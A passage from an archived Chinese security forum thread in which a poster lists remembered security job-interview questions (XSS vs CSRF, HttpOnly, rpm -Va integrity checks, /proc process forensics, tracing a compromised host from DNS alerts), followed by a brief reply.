+<li>区别 =&gt; <a href="https://www.cnblogs.com/zztac/p/11371149.html" rel="noopener noreferrer nofollow ugc">链接</a>,          udf提权 =&gt; <a href="https://blog.csdn.net/qq_36119192/article/details/84863268" rel="noopener noreferrer nofollow ugc">链接</a>
+</li>
+</ul>
+</li>
+<li>
+<p>xss 和 csrf 有什么区别 （知道但是说不出来） =&gt; <a href="https://www.cnblogs.com/twlr/p/12287454.html" rel="noopener noreferrer nofollow ugc">链接</a></p>
+</li>
+<li>
+<p>httponly是什么原理，httponly能不能防止xss，有没有办法绕过httponly</p>
+</li>
+<li>
+<p>有一台centos的主机在，怎么看他那些命令被修改过，rpm -Va什么原理，能删掉吗</p>
+</li>
+<li>
+<p>你看到进程是以./xxxx运行的，怎么找到他的文件位置（ll /proc/*/exe）</p>
+</li>
+<li>
+<p>/proc/1111/xxxx 是delete状态还能恢复文件吗（有没有知道的大佬告诉告诉弟弟）</p>
+</li>
+</ul>
+
+附加题
+<p>天眼上有一条告警，是内网dns服务器到外面的dns的解析记录的告警，只有进出口的流量，没有内网的横向流量，问怎么找到受害主机</p>
+<p>当时太紧张了，结果这么简单问题都没答上来，气的很，在里面还疯狂回忆dns协议原理，想半天有屁用，直接看解析的ip，然后在日志里看谁和这个ip有过交互，谁就是受害主机啊。</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>2</span></div></article><article id="p27" class="post"><div class="posthead"><span class="av" aria-hidden="true" style="background:hsl(77 45% 37%)">P</span><a class="author" href="../../../archive.html?author=pplu">pplu</a><time class="stamp">2020-07-22 17:40</time><a href="#p27" class="number">#27</a></div><div class="text"><p>不错的贴子，虽然我用不到</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=19">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
